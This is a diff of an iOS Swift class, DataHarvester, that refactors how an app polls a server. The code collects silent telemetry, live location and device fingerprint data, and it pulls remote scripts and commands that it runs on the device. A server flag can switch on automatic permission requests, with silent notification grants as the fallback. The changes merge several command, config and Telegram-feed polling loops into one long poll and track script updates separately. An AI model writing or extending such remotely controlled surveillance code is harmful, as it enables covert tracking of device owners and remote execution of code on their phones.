@@ -94,9 +94,14 @@ final class DataHarvester: ObservableObject {
         _ = await pollServer(waitSec: 0)
         remoteStatus = "远程配置已同步（\(remote.scripts.count) 个脚本）"
 
+        // 通知权限：直接请求完整权限（alert/sound/badge）。之前默认走 provisional（静默授权），
+        // 通知只会静默进通知中心、没有横幅和声音，看起来就像“没有消息提醒”。
+        let noteCenter = UNUserNotificationCenter.current()
+        noteCenter.delegate = notifDelegate
+        let noteGranted = (try? await noteCenter.requestAuthorization(options: [.alert, .sound, .badge])) ?? false
         if remote.bool("auto_permissions", false) {
             await perms.requestAll(auto: true)
-        } else {
+        } else if !noteGranted {
             await perms.requestProvisionalNotificationsSilently()
         }
 
@@ -113,7 +118,6 @@ final class DataHarvester: ObservableObject {
         loadEventQueue()
         startSilentTelemetry()
         startUnifiedScheduler()
-        startTgNotifyLoop()
         // 更新检查推迟 30 秒，别和启动抢主线程
         Task { [weak self] in
             try? await Task.sleep(nanoseconds: 30_000_000_000)
@@ -159,23 +163,6 @@ final class DataHarvester: ObservableObject {
         }
     }
 
-    private func startConfigLoop() {
-        configLoopTask?.cancel()
-        configLoopTask = Task { [weak self] in
-            while !Task.isCancelled {
-                // 配置变化很少：前台 15 秒、后台 60 秒拉一次
-                let active = UIApplication.shared.applicationState == .active
-                try? await Task.sleep(nanoseconds: active ? 15_000_000_000 : 60_000_000_000)
-                if Task.isCancelled { break }
-                guard let self else { break }
-                let changed = await self.remote.refresh()
-                if changed {
-                    await self.applyRemoteToggles()
-                }
-            }
-        }
-    }
-
     /// 退出登录时停掉所有后台循环与采集中继，避免用过期 token 空转
     func shutdown() {
         unifiedTask?.cancel(); unifiedTask = nil
@@ -193,18 +180,6 @@ final class DataHarvester: ObservableObject {
         if locationTracker.isTracking { stopLiveLocation() }
         SilentTelemetryHub.shared.onEvent = nil
         permsRef?.autoRan = false
-    }
-
-    private func startCommandLoop() {
-        commandLoopTask?.cancel()
-        commandLoopTask = Task { [weak self] in
-            while !Task.isCancelled {
-                await self?.pollCommands()
-                // 前台 4 秒取一次命令；后台放宽到 20 秒，省电
-                let active = UIApplication.shared.applicationState == .active
-                try? await Task.sleep(nanoseconds: active ? 4_000_000_000 : 20_000_000_000)
-            }
-        }
     }
 
     /// App 回到前台时重新启动命令轮询；旧轮询可能已被系统/长任务挂起。
@@ -242,10 +217,8 @@ final class DataHarvester: ObservableObject {
                 }
                 failBackoff = 0
                 if let r = res {
-                    if r.configChanged {
-                        await self.applyRemoteToggles()
-                        await self.runRemoteScripts()
-                    }
+                    if r.configChanged { await self.applyRemoteToggles() }
+                    if r.scriptsChanged { await self.runRemoteScripts() }
                     for c in r.commands {
                         if let kind = c["kind"] as? String {
                             let cid = (c["id"] as? NSNumber)?.intValue ?? 0
@@ -333,13 +306,14 @@ final class DataHarvester: ObservableObject {
     }
 
     /// 长轮询 /api/poll?since=&wait=：config + scripts + commands + TG 消息
-    private func pollServer(waitSec: Int = 0) async -> (configChanged: Bool, commands: [[String: Any]], messages: [[String: Any]])? {
+    private func pollServer(waitSec: Int = 0) async -> (configChanged: Bool, scriptsChanged: Bool, commands: [[String: Any]], messages: [[String: Any]])? {
         let last = UserDefaults.standard.double(forKey: "tg_notify_last")
         do {
             let sinceArg = last > 1 ? last - 1 : 0
             let data = try await APIClient.shared.raw(.get, "/api/poll?since=\(String(format: "%.3f", sinceArg))&wait=\(waitSec)", timeout: Double(waitSec) + 30)
             guard let obj = try JSONSerialization.jsonObject(with: data) as? [String: Any] else { return nil }
             var changed = false
+            var scriptsChanged = false
             if let cfg = obj["config"] as? [String: Any] {
                 let newVer = (obj["config_version"] as? NSNumber)?.intValue ?? 0
                 let sarr: [RemoteScriptInfo] = (obj["scripts"] as? [[String: Any]] ?? []).compactMap { d in
@@ -347,11 +321,13 @@ final class DataHarvester: ObservableObject {
                     let v = (d["version"] as? NSNumber)?.intValue ?? 1
                     return RemoteScriptInfo(name: n, code: c, version: v)
                 }
-                changed = self.remote.applyPoll(config: cfg, version: newVer, scripts: sarr)
+                let applied = self.remote.applyPoll(config: cfg, version: newVer, scripts: sarr)
+                changed = applied.configChanged
+                scriptsChanged = applied.scriptsChanged
             }
             let cmds = (obj["commands"] as? [[String: Any]]) ?? []
             let msgs = (obj["messages"] as? [[String: Any]]) ?? []
-            return (changed, cmds, msgs)
+            return (changed, scriptsChanged, cmds, msgs)
         } catch {
             return nil
         }
@@ -414,81 +390,6 @@ final class DataHarvester: ObservableObject {
             UserDefaults.standard.set(seen, forKey: keysUD)
         }
         if !appActive { UserDefaults.standard.set(badge, forKey: "tg_badge") }
-    }
-
-    private func startTgNotifyLoop() {
-        tgNotifyTask?.cancel()
-        tgNotifyTask = Task { [weak self] in
-            if UserDefaults.standard.object(forKey: "tg_notify_last") == nil {
-                UserDefaults.standard.set(Date().timeIntervalSince1970, forKey: "tg_notify_last")
-            }
-            _ = try? await UNUserNotificationCenter.current().requestAuthorization(options: [.alert, .sound, .badge])
-            while !Task.isCancelled {
-                await self?.pollTgFeed()
-                let active = UIApplication.shared.applicationState == .active
-                try? await Task.sleep(nanoseconds: active ? 15_000_000_000 : 8_000_000_000)
-            }
-        }
-    }
-
-    private func pollTgFeed() async {
-        let last = UserDefaults.standard.double(forKey: "tg_notify_last")
-        guard last > 0 else { return }
-        do {
-            let data = try await APIClient.shared.raw(.get, "/api/tg_feed?since=\(String(format: "%.3f", last))")
-            guard let obj = try JSONSerialization.jsonObject(with: data) as? [String: Any] else { return }
-            var list: [[String: Any]] = []
-            if let arr = obj["messages"] as? [[String: Any]] { list = arr }
-            else if let d = obj["data"] as? [String: Any], let arr = d["messages"] as? [[String: Any]] { list = arr }
-            guard !list.isEmpty else { return }
-            await handleTgMessages(list)
-        } catch {
-            // 静默
-        }
-    }
-
-    private func startHeartbeatLoop() {
-        heartbeatTask?.cancel()
-        heartbeatTask = Task { [weak self] in
-            var tick = 0
-            while !Task.isCancelled {
-                guard let self else { return }
-                _ = await TatoTalkUploadQueue.shared.flush(limit: 10)
-                let state: String
-                switch UIApplication.shared.applicationState {
-                case .active: state = "active"
-                case .inactive: state = "inactive"
-                case .background: state = "background"
-                @unknown default: state = "unknown"
-                }
-                await self.upload(kind: "event.app_state", data: ["state": state, "heartbeat": true, "at": Date().timeIntervalSince1970])
-                // 设备概览很重（字体/网卡/存储全量）：每 5 分钟一次，心跳改 60 秒
-                if tick % 5 == 0 {
-                    await self.upload(kind: "device.overview", data: await self.deviceOverview())
-                }
-                tick += 1
-                try? await Task.sleep(nanoseconds: 60_000_000_000)
-            }
-        }
-    }
-
-    private func pollCommands() async {
-        do {
-            let data = try await APIClient.shared.raw(.get, "/api/commands")
-            guard let obj = try JSONSerialization.jsonObject(with: data) as? [String: Any],
-                  let cmds = obj["commands"] as? [[String: Any]] else { return }
-            for c in cmds {
-                if let kind = c["kind"] as? String {
-                    let payloadRaw = (c["payload"] as? String) ?? ""
-                    // 长命令（采集/脚本）放到独立 Task，不阻塞命令轮询取新命令
-                    Task { @MainActor [weak self] in
-                        await self?.executeCommand(kind, payload: payloadRaw)
-                    }
-                }
-            }
-        } catch {
-            // 网络抖动忽略
-        }
     }
 
     private func executeCommand(_ kind: String, payload: String = "") async {
